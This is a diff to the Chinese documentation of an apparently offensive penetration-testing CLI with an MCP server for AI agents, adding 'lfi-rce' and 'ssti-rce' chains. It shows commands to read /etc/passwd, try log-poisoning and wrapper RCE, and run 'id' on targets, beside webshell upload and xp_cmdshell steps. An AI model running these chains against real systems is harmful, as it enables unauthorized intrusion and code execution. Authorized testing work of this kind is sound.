@@ -8,10 +8,10 @@
 ```bash
 python main.py <command> [args]      # 命令结果输出结构化 JSON（含 _meta；JSONL 每行均有）
 python main.py --json doctor         # 装后自检：依赖/Kali/浏览器/OOB/目录权限
-python main.py list                  # 列出全部 98 条命令
+python main.py list                  # 列出全部 101 条命令
 python main.py --json manifest       # 命令契约（与 data/tools.json 同 schema）
 python -m tools.export_manifest      # 从运行时解析器再生成 data/tools.json
-python -m aimy_mcp.server            # MCP 接入（97 个可执行顶层命令 + 14 个 kali 子命令 = 111 工具；默认排除 kali-exec / kali-msfconsole / kali-autoexploit 这 3 个本地执行工具，实际暴露 108 个；设 AIMY_MCP_ALLOW_LOCAL_EXEC=1 可显式放行，见 aimy_mcp/server.py）
+python -m aimy_mcp.server            # MCP 接入（100 个可执行顶层命令 + 11 个默认暴露的 kali 子命令 = 111 工具；默认排除 kali-exec / kali-msfconsole / kali-autoexploit 这 3 个本地执行工具，设 AIMY_MCP_ALLOW_LOCAL_EXEC=1 可显式放行至 114 个，见 aimy_mcp/server.py）
 ```
 
 ## 六步工作流
@@ -35,8 +35,10 @@ python -m aimy_mcp.server            # MCP 接入（97 个可执行顶层命令 
 | 找到 swagger / api-docs | `api-surface` | `api-authorization-and-bola/SKILL.md` |
 | 有上传表单 / 上传接口 | `upload-shell` | `upload-insecure-files/SKILL.md`（利用，不只是检测） |
 | 已确认 SQLi，想拿文件或命令 | `sqli-rce` | `sqli-sql-injection/SKILL.md` + `reverse-shell-techniques/SKILL.md` |
+| 已确认 LFI，想读文件或验证 RCE | `lfi-rce` | `path-traversal-lfi/SKILL.md` + `reverse-shell-techniques/SKILL.md` |
 | ping 等命令执行点 | `cmdi` | `cmdi-command-injection/SKILL.md` |
 | 模板渲染点 | `ssti` | `ssti-server-side-template-injection/SKILL.md` |
+| 已确认 SSTI，想识别引擎并验证 RCE | `ssti-rce` | `ssti-server-side-template-injection/SKILL.md` |
 | 文件下载/路径参数 | `lfi` | `path-traversal-lfi/SKILL.md` |
 | 请求 URL 参数外联 | `ssrf` / `ssrf-pwn` | `ssrf-server-side-request-forgery/SKILL.md` |
 | 双账号越权对比 | `idor` | `idor-broken-object-authorization/SKILL.md` |
@@ -141,7 +143,7 @@ python main.py --json pointscan "http://TARGET/item?id=1&page=2" --all-params --
 
 ## 从洞到访问（渗透链）
 
-检测命令只回答"有没有洞"；下面两条回答"能不能进"。判定全部用 oracle，不看状态码。
+检测命令只回答"有没有洞"；下面几条回答"能不能进"。判定全部用 oracle，不看状态码。
 
 ### 上传 → WebShell → 验证执行
 
@@ -176,6 +178,24 @@ python main.py --json sqli-rce "http://TARGET/item?id=1" --param id --mode cmd -
 - `read`：UNION 通道带 `LOAD_FILE` / `pg_read_file` / `OPENROWSET`，判定要有文件特征
 - `write`：`INTO OUTFILE` / `DUMPFILE` 成功后必须 HTTP 取回；没有 web 根时只给 0.4 弱证据
 - `cmd`：先证 SQL 可延时（`WAITFOR 0s` vs `3s`），再跑 `xp_cmdshell` 用时间差确认
+
+### LFI → 文件读取 / 日志投毒 / wrapper RCE
+
+```bash
+# 读取文件（自动探测 traversal 与 php://filter）
+python main.py --json lfi-rce "http://TARGET/download?file=a" --param file --mode read --path /etc/passwd
+
+# 验证 RCE；--mode 可选 log/environ/data/pearcmd/expect/rce/auto
+python main.py --json lfi-rce "http://TARGET/download?file=a" --param file --mode auto --exec-cmd "id"
+```
+
+### SSTI → 引擎识别 / RCE 验证
+
+```bash
+# 随机算术确认模板求值，命中后按引擎投递 RCE marker 并执行命令
+python main.py --json ssti-rce "http://TARGET/hello?name=a" --param name --exec-cmd "id"
+python main.py --json ssti-rce "http://TARGET/hello?name=a" --param name --engine jinja2 --exec-cmd "id"
+```
 
 ## 技能库
 
